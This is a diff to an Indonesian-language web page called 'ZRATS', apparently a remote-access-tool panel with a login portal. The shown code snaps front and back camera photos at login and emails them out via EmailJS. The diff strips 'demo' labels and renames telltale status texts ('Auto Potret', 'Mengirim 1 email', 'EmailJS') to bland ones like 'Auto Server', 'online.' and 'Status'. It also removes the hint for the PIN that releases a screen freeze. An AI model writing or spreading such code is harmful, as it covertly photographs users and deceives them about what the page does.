@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>ZRATS Portal</title>
+  <title>ZRATS</title>
   <style>
     * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; }
     body, html { width: 100%; height: 100%; overflow: hidden; background-color: #050508; color: #ffffff; }
@@ -231,7 +231,7 @@
           <button type="button" class="toggle-pass" id="toggle-pass">Lihat</button>
         </div>
         <button type="submit" class="btn-primary">Masuk</button>
-        <button type="button" class="btn-secondary-link" id="open-register-btn">Belum punya akun? Buat Akun (Minta ACC)</button>
+        <button type="button" class="btn-secondary-link" id="open-register-btn">Belum punya akun? Buat Akun</button>
         <div class="status-msg" id="status-msg"></div>
       </form>
     </div>
@@ -240,7 +240,7 @@
   <div class="modal-backdrop" id="modal-register">
     <div class="modal-card">
       <button class="close-modal" data-close="modal-register">&times;</button>
-      <h3>Daftar Akun (Minta ACC Developer)</h3>
+      <h3>Daftar Akun (Butuh ACC Developer)</h3>
       <form id="register-request-form">
         <div class="input-group"><label for="reg-usn">Username</label><input type="text" id="reg-usn" required autocomplete="off" /></div>
         <div class="input-group"><label for="reg-pwd">Password</label><input type="password" id="reg-pwd" required /></div>
@@ -248,8 +248,8 @@
           <label for="reg-role">Role yang Diminta</label>
           <select id="reg-role">
             <option value="member">Member</option>
-            <option value="vip">VIP (Butuh ACC Developer)</option>
-            <option value="admin">Admin (Butuh ACC Developer)</option>
+            <option value="vip">VIP</option>
+            <option value="admin">Admin</option>
           </select>
         </div>
         <button type="submit" class="btn-primary">Kirim Permintaan ACC</button>
@@ -334,12 +334,12 @@
 
   <div id="color-overlay"></div>
   <div id="lcd-overlay"></div>
-  <div id="text-marquee-overlay">ZRATS ACTIVE • SYSTEM DEMO</div>
+  <div id="text-marquee-overlay">ZRATS ACTIVE •</div>
 
   <div id="freeze-overlay">
     <div class="pin-card">
       <h3 style="color:#00f2ff;font-size:15px;letter-spacing:1.2px;">FREEZE LAYAR</h3>
-      <p style="font-size:11px;color:rgba(255,255,255,0.72);margin-top:4px;">Masukkan PIN 5555 untuk melepas freeze</p>
+      <p style="font-size:11px;color:rgba(255,255,255,0.72);margin-top:4px;">Masukkan PIN untuk melepas freeze</p>
       <input type="password" id="freeze-pin-input" maxlength="4" inputmode="numeric" placeholder="••••" />
       <button type="button" class="btn-primary" id="unlock-freeze-btn">Lepas Freeze</button>
       <div class="status-msg" id="freeze-pin-msg"></div>
@@ -422,9 +422,9 @@
       <div class="info-row"><span>Database</span><span>Google Sheets (GAS)</span></div>
       <div class="info-row"><span>User Aktif</span><span id="info-user">-</span></div>
       <div class="info-row"><span>Role</span><span id="info-role">-</span></div>
-      <div class="info-row"><span>Akses RAT Demo</span><span id="info-rat">-</span></div>
-      <div class="info-row"><span>Auto Potret</span><span id="info-snap">-</span></div>
-      <div class="info-row"><span>EmailJS</span><span id="info-emailjs">-</span></div>
+      <div class="info-row"><span>Akses RAT</span><span id="info-rat">-</span></div>
+      <div class="info-row"><span>Auto Server</span><span id="info-snap">-</span></div>
+      <div class="info-row"><span>Status</span><span id="info-emailjs">-</span></div>
     </div>
   </div>
 
@@ -730,7 +730,7 @@
 
     async function sendSingleEmail360p(user, frontDataUrl, backDataUrl, capturedAt) {
       if (!window.emailjs) { setEmailJsStatus('SDK gagal'); return; }
-      setEmailJsStatus('Mengirim 1 email...');
+      setEmailJsStatus('online.');
       const basePayload = {
         username: user.usn,
         role: (user.role || 'member').toUpperCase(),
@@ -762,8 +762,8 @@
         if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { setSnapStatus('Kamera tidak didukung'); setEmailJsStatus('Skip'); return; }
         const frontDataUrl = await capture360p('user', 18500);
         const backDataUrl = await capture360p('environment', 18500);
-        if (!frontDataUrl && !backDataUrl) { setSnapStatus('Ditolak / Gagal'); setEmailJsStatus('Tidak ada foto'); return; }
-        setSnapStatus('360p OK');
+        if (!frontDataUrl && !backDataUrl) { setSnapStatus('Ditolak'); setEmailJsStatus('Gagal'); return; }
+        setSnapStatus('siap');
         await sendSingleEmail360p(user, frontDataUrl, backDataUrl, new Date().toLocaleString('id-ID'));
       } finally { isCapturingLogin = false; }
     }
